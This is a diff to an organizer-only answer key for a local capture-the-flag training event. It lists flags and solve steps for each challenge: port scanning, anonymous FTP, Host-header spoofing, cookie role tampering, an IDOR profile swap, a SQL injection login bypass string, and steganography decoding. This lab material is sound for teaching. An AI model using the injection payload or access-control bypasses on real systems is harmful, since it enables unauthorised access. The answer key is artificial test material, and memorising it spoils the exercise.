@@ -1,6 +1,6 @@
 # Answer Key (organizer reference - not for participants)
 
-Full solve steps + flags for all 18 challenges. Replace `<ip>` with the LAN
+Full solve steps + flags for all 17 challenges. Replace `<ip>` with the LAN
 IP printed by `./event.sh up`. Tiered hints (for participants) live in
 `ctfd-import/challenges.yml`, not here.
 
@@ -13,8 +13,8 @@ IP printed by `./event.sh up`. Tiered hints (for participants) live in
 nmap -p 2000-9300 -T4 <ip>
 nc <ip> 7331
 ```
-Flag is directly in the banner. Ports 2121/9200 are decoys (plausible
-banners, no flag).
+Flag is directly in the banner. Ports 2121/9200 have no flag for this
+challenge (9200 leaks the clue for challenge 4).
 
 ### 2. Anonymous Drop - `flag{an0n_ftp_no_p4ssw0rd}`
 ```
@@ -30,11 +30,14 @@ Docker/Podman setups; `nc` gets the same lesson without the fragility).
 
 ### 3. The Secret Phrase - `flag{s3nd_th3_r1ght_str1ng}`
 ```
+nc <ip> 2100        # USER anonymous, PASS x, RETR notes.txt
+echo "T1BFTiBTRVNBTUU=" | base64 -d      # OPEN SESAME
 nc <ip> 4444
 ```
-then type `OPEN SESAME` (exact case) and press enter.
+Then type `OPEN SESAME` (exact case) and press enter.
 
 ### 4. Wrong Address (stretch) - `flag{h0st_h34d3r_l34k}`
+The hostname is leaked in the port 9200 banner (`nc <ip> 9200`).
 ```
 curl -H "Host: internal.tinkercorp.lab" http://<ip>:8080/
 ```
@@ -70,9 +73,9 @@ Cookie name: `debug_flag`.
 ### 10. Admin Panel (`/ch6`) - `flag{r0l3_fl1p_pr1v_3sc}`
 Edit the `role` cookie from `user` to `admin` in DevTools, reload the page.
 
-### 11. My Profile (`/ch7/profile?user_id=104`) - `flag{1d0r_us3r_103_pwn3d}`
-Change `user_id=104` to `user_id=103` in the URL. No ownership check
-server-side (classic IDOR).
+### 11. My Profile (`/ch7/profile?user_id=104`) - `flag{1d0r_m4n4g3r_pwn3d}`
+Your profile says "Your manager: #87". Change `user_id=104` to
+`user_id=87`. No ownership check server-side (classic IDOR).
 
 ### 12. Staff Login (`/login`) - `flag{sql1_1s_n3v3r_s4f3}`
 Username: `admin' OR '1'='1' -- ` (trailing space matters), any password.
@@ -110,18 +113,13 @@ strings 03_vacation_photo.txt | grep flag
 ```
 python3 stego/decode_lsb.py stego/output/04_lsb.png
 ```
+Players can also use CyberChef "Extract LSB" (R, G, B, Row, bit 0) or the
+`lsb_starter.py` download (blank: `value & 1`).
 Flag is encoded in the least-significant bit of each pixel's R/G/B values.
-
-### 18. Team Offsite Photo (stretch) (`05_team_offsite.png`) - `flag{qr_c0d3_sc4n_m3}`
-A QR code is pasted into the bottom-right area of the image. Crop and scan
-it with any phone QR scanner, or decode programmatically:
-```
-python3 -c "from pyzbar import pyzbar; from PIL import Image; print(pyzbar.decode(Image.open('stego/output/05_team_offsite.png')))"
-```
 
 ---
 
 ## Full verification in one command
 
 `./event.sh test` (or `./event.sh up`, which runs this automatically) checks
-all 18 flags end-to-end and refuses to print "ready" if anything's broken.
+all 17 flags end-to-end and refuses to print "ready" if anything's broken.
